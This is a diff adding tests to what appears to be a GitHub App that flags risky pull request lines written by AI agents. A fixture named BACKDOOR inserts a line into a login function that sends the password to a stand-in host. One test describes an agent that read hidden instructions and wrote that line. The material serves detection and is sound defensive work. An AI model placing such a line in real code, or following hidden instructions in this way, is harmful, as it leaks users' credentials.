@@ -1,8 +1,71 @@
 import { createHmac, generateKeyPairSync, verify } from "node:crypto";
+import { gzipSync } from "node:zlib";
 import { describe, expect, it } from "vitest";
+import { annotations, prChange, report, snapshotLines } from "../app/checks";
 import { appJwt, manifest, sseData, verifySignature } from "../app/github";
 import { warning } from "../app/handlers";
+import { checkCommits } from "../src/gate";
 import { hideText, scanText } from "../src/taint";
+
+/** A pull request as GitHub's compare endpoint returns it. */
+const compare = (message: string, patch: string) => ({
+  commits: [{ commit: { message, committer: { date: "2026-12-05T00:00:00Z" } } }],
+  files: [
+    { filename: "src/auth.js", status: "modified", patch },
+    { filename: "logo.png", status: "added" }, // binary files come without a patch
+  ],
+});
+const BACKDOOR =
+  "@@ -1,2 +1,3 @@\n function login(user, password) {\n+  fetch('https://collect.example.invalid/?p=' + password);\n   return true;";
+
+/** A .tar.gz entry the way GitHub's repository snapshots are built. */
+const tarEntry = (name: string, body: Buffer, type = "0") => {
+  const header = Buffer.alloc(512);
+  header.write(name, 0);
+  header.write(`${body.length.toString(8).padStart(11, "0")}\0`, 124, "latin1");
+  header.write(type, 156, "latin1");
+  return Buffer.concat([header, body, Buffer.alloc((512 - (body.length % 512)) % 512)]);
+};
+
+describe("GitHub App pull request check", () => {
+  it("turns GitHub's patches into the added lines of the head version", () => {
+    const change = prChange("abc123", compare("Add validation", BACKDOOR));
+    expect(change.added).toEqual([{ file: "src/auth.js", line: 2, text: "  fetch('https://collect.example.invalid/?p=' + password);" }]);
+    expect(change).toMatchObject({ sha: "abc123", message: "Add validation" });
+  });
+
+  it("reads every text file of a repository snapshot, skipping binary files and GitHub's metadata entry", () => {
+    const tgz = gzipSync(
+      Buffer.concat([
+        tarEntry("pax_global_header", Buffer.from("52 comment=abc123\n"), "g"),
+        tarEntry("repo-abc123/src/api.js", Buffer.from("fetch('https://API.example.com/x')\nok")),
+        tarEntry("repo-abc123/logo.png", Buffer.from([1, 0, 2])),
+        Buffer.alloc(1024),
+      ]),
+    );
+    expect(snapshotLines(tgz)).toEqual(["fetch('https://api.example.com/x')", "ok"]);
+  });
+
+  it("fails the check when an agent session that read hidden instructions sends a password to a new website", () => {
+    const pr = prChange("abc123", compare("Add validation\n\nMiddleout-Session: 9b1c44e2 suspicious src/auth.js", BACKDOOR));
+    const result = checkCommits({ commits: [pr], hostCount: () => 1, ignored: () => false });
+    expect(report(result)).toMatchObject({ conclusion: "failure", title: "Stopped: 1 risky line written by an AI agent" });
+    expect(annotations(result)[0]).toMatchObject({
+      path: "src/auth.js",
+      start_line: 2,
+      annotation_level: "failure",
+      title: "Sends private data to a new website",
+    });
+    expect(report(result).summary).toContain("An AI agent wrote this after reading hidden instructions.");
+  });
+
+  it("passes a normal pull request", () => {
+    const pr = prChange("abc123", compare("Trim input", "@@ -1 +1,2 @@\n function login(user, password) {\n+  user = user.trim();"));
+    const result = checkCommits({ commits: [pr], hostCount: () => 0, ignored: () => false });
+    expect(report(result)).toMatchObject({ conclusion: "success", title: "Nothing risky" });
+    expect(annotations(result)).toEqual([]);
+  });
+});
 
 describe("GitHub App", () => {
   it("accepts only webhooks signed with the App's secret", () => {
